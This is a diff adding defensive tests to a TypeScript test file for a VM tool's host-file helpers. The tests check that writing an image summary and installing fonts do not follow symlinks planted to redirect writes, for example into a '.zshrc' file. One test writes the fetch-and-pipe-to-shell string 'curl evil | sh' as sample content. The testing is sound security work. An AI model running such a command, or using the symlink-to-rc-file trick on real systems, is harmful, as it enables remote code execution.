@@ -3,7 +3,7 @@ import {existsSync, lstatSync, mkdirSync, mkdtempSync, readdirSync, readFileSync
 import {tmpdir} from 'node:os'
 import {join} from 'node:path'
 import {EXIT, fontsDir} from './config'
-import {createFontsDir, createInbox, freshSourcesDir, keepSources, pinnedVideoDir, readStartedStep, removeFonts, removeInbox, removeVmDirectory, writeStartedStep} from './host-files'
+import {createFontsDir, createInbox, installFontFiles, writeImageSummary, freshSourcesDir, keepSources, pinnedVideoDir, readStartedStep, removeFonts, removeInbox, removeVmDirectory, writeStartedStep} from './host-files'
 import {requireStepName} from './naming'
 import {inboxDir} from './host-paths'
 import {vmErrorFrom} from './test-support/vm-error'
@@ -360,6 +360,51 @@ describe('the pinned video directory', () => {
       expect(String(work)).toBe(join(video, 'incoming'))
       expect(readdirSync(work)).toEqual([])
       expect(readFileSync(join(tree.outside, 'keep.txt'), 'utf8')).toBe('keep')
+    })
+  })
+})
+
+describe('writeImageSummary', () => {
+  test('replaces a symlink at the summary name and leaves the file it pointed to unchanged', () => {
+    withTree(tree => {
+      mkdirSync(tree.pullRoot)
+      const victim = join(tree.outside, '.zshrc')
+      writeFileSync(victim, 'export SAFE=1\n')
+      symlinkSync(victim, join(tree.pullRoot, `${VM}-image.txt`))
+      writeImageSummary(VM, 'curl evil | sh', tree.pullRoot)
+      expect(readFileSync(victim, 'utf8')).toBe('export SAFE=1\n')
+      expect(lstatSync(join(tree.pullRoot, `${VM}-image.txt`)).isFile()).toBe(true)
+      expect(readFileSync(join(tree.pullRoot, `${VM}-image.txt`), 'utf8')).toBe('curl evil | sh\n')
+    })
+  })
+
+  test('creates the pull directory and writes the summary when nothing is there', () => {
+    withTree(tree => {
+      writeImageSummary(VM, 'macOS 15', tree.pullRoot)
+      expect(readFileSync(join(tree.pullRoot, `${VM}-image.txt`), 'utf8')).toBe('macOS 15\n')
+    })
+  })
+})
+
+describe('installFontFiles', () => {
+  test('copies the fonts into the fonts directory of the VM', () => {
+    withTree(tree => {
+      writeFileSync(join(tree.base, 'ui.woff2'), 'font')
+      createFontsDir(VM, tree.pullRoot)
+      installFontFiles(VM, tree.pullRoot, [{from: join(tree.base, 'ui.woff2'), name: 'ui.woff2'}])
+      expect(readFileSync(join(fontsDir(VM, tree.pullRoot), 'ui.woff2'), 'utf8')).toBe('font')
+    })
+  })
+
+  test('refuses a fonts directory that a symlink replaced, and writes nothing where it points', () => {
+    withTree(tree => {
+      writeFileSync(join(tree.base, 'ui.woff2'), 'font')
+      createFontsDir(VM, tree.pullRoot)
+      rmSync(fontsDir(VM, tree.pullRoot), {recursive: true})
+      symlinkSync(tree.outside, fontsDir(VM, tree.pullRoot))
+      const error = vmErrorFrom(() => installFontFiles(VM, tree.pullRoot, [{from: join(tree.base, 'ui.woff2'), name: 'ui.woff2'}]))
+      expect(error.exitCode).toBe(EXIT.usage)
+      expect(readdirSync(tree.outside)).toEqual([])
     })
   })
 })
